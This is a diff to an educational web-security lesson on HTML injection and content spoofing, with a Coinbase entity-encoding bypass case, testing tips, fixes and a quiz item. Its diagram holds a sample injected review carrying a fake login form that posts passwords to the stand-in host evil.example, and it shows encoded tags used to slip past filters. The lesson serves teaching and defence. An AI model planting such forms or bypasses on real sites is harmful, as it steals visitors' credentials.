@@ -26,7 +26,7 @@ Websites show text that visitors wrote: reviews, comments, names, error messages
 
 Sometimes the site turns HTML into harmless text, so tags don't work, but it still shows whatever words you choose in a trusted spot. Writing a fake official-looking message there is **content spoofing**.
 
-Neither one runs JavaScript. That's the difference from <RoomLink slug="xss">Cross-Site Scripting</RoomLink>. Both depend on fooling a person, so programs usually rate them lower, and some don't pay for them at all.
+Neither one runs JavaScript. That's the difference from <RoomLink slug="xss">Cross-Site Scripting</RoomLink> (XSS), where the attacker's JavaScript runs in the page. Both depend on fooling a person (social engineering), so programs usually rate them lower, and some don't pay for them at all.
 
 **Words to know**
 
@@ -36,6 +36,7 @@ Neither one runs JavaScript. That's the difference from <RoomLink slug="xss">Cro
 - **Phishing** — tricking people into handing over passwords or other secrets with a fake message, page or form.
 - **Social engineering** — attacks that work by fooling people rather than breaking software.
 - **HTML entity** — a code that stands for a character, like `&#60;` for `<`. Browsers display it as the character.
+- **Encode / decode** — encoding turns special characters into harmless codes (like `&#60;` for `<`); decoding turns the codes back into the real characters.
 
 </Task>
 
@@ -57,7 +58,7 @@ A site shows visitors' reviews as HTML. The attacker's "review" is really a fake
       from: 'attacker',
       to: 'site',
       label: 'Posts a "review"',
-      caption: 'The attacker posts a review that is really HTML: a heading saying "Session expired" and a password box that sends to their own site.',
+      caption: "The attacker posts a review that is really HTML: a heading saying \"Session expired\" and a password box that sends to their own site. (The real request would be URL-encoded; it's shown readable here.)",
       detail: "POST /reviews HTTP/1.1\nHost: reviews.example\n\ntext=<h3>Session expired. Log in again:</h3><form action=\"https://evil.example/steal\" method=\"POST\"><input name=\"pw\" type=\"password\"><button>Log in</button></form>",
     },
     {
@@ -92,7 +93,7 @@ No JavaScript ran at any point. The whole attack relied on the visitor trusting 
 
 Coinbase let users write reviews of apps. It removed HTML tags from reviews, so typing `<h1>This is a test</h1>` just showed the words.
 
-A hacker wrote the same tags as **HTML entities** instead: every character as its number code, starting with `&#60;` for `<`. Coinbase's filter didn't recognise those as tags and let them through. Then, when showing the review, the page turned the codes back into real characters, so they became working HTML. He used it to show a username box and a password box inside a review.
+A hacker wrote the same tags as **HTML entities** instead: every character as its number code, starting with `&#60;` for `<`. Coinbase's filter didn't recognise those as tags and let them through. Then Coinbase's own code decoded those codes back into real characters before putting the review on the page, so they became working HTML. He used it to show a username box and a password box inside a review.
 
 Because it only works if someone is fooled into typing their password, Coinbase paid less than for a bug that needs no help from the victim.
 
@@ -114,15 +115,15 @@ A hacker replaced `access_denied` with a message of their own, along the lines o
 
 - Anywhere your words appear on a page: reviews, comments, profile fields, search results, error and status messages.
 - Try a harmless tag such as `<b>test</b>`. If "test" shows in bold, the site is including your HTML.
-- If tags are removed, try encoded versions: HTML entities (`&#60;b&#62;test&#60;/b&#62;`) and URL encoding (`%3Cb%3Etest`).
+- If tags are removed, try encoded versions: HTML entities (`&#60;b&#62;test&#60;/b&#62;`) and URL encoding (`%3Cb%3Etest%3C%2Fb%3E`).
 - Text that comes straight from the address bar, like `?error=` or `?message=`, is a classic content-spoofing spot.
 - If HTML works, check whether scripts run too. That would be <RoomLink slug="xss">Cross-Site Scripting</RoomLink>, a far more serious bug.
-- Test safely: use obviously fake test text, and never build a form that really collects anyone's password.
+- Test safely: use obviously fake test text, test where only you can see the result when you can, delete test reviews or comments afterwards, and never build a form that really collects anyone's password.
 
 **How developers fix it**
 
 - Encode visitors' text before putting it in a page, so tags show as text (the same fix as for XSS).
-- Decode first, then clean. Coinbase cleaned the text and decoded it afterwards, which brought the tags back to life.
+- If the site must decode text (for example HTML entities), decode it *before* encoding or checking it, never after. Coinbase cleaned the text first and decoded it afterwards, which brought the tags back to life.
 - Don't print messages taken from the address. Send a short code like `error=1` and show a fixed message the site wrote itself.
 
 </Task>
@@ -143,7 +144,7 @@ A hacker replaced `access_denied` with a message of their own, along the lines o
   room="html-injection"
   client:visible
   prompt="Tricking people into handing over passwords with a fake message or form is called ___."
-  answer={['phishing']}
+  answer={['phishing', 'phishing attack', 'a phishing attack']}
   hint="It sounds like a sport with a rod and a line."
 />
 
